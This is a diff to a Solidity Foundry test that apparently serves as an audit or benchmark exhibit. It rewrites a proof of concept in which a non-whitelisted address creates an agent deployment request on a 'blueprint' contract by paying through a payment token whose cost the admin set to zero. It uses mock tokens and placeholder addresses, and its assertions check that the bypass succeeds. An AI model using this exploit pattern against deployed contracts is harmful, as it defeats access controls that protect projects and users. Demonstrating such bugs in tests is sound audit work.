@@ -2,34 +2,39 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 
 contract Exploit_201_L10_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_admin_action", 1);
 
-        MockERC721 nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
+        address attacker = address(0xB0B);
+        bytes32 pid = keccak256("whitelist-bypass-zero-cost-project");
 
-        address attacker = address(0xBEEF);
-        uint256 tokenId = 12345;
-        nft.mint(attacker, tokenId);
+        // Admin configures the payment token with a zero create-agent cost.
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
 
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker already whitelisted");
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker unexpectedly whitelisted");
 
         bytes memory data = abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            projectId,
+            "createAgentWithToken(bytes32,string,address,string,address)",
+            pid,
             "base64Proposal",
             address(0),
-            "https://example.com",
-            tokenId
+            "https://server.example",
+            address(mockToken)
         );
 
         vm.prank(attacker);
-        bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
+        bool ok = _bypass("nonWhitelistedCreatesAgentViaZeroCostToken", address(blueprint), data);
         assertTrue(ok, "bypass failed");
 
-        assertEq(blueprint.getLatestUserProjectID(attacker), projectId, "agent not created");
+        // Forbidden effect: a non-whitelisted user created an agent/deployment request.
+        assertTrue(
+            blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0),
+            "no deployment request created for attacker"
+        );
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker should still not be whitelisted");
     }
 }
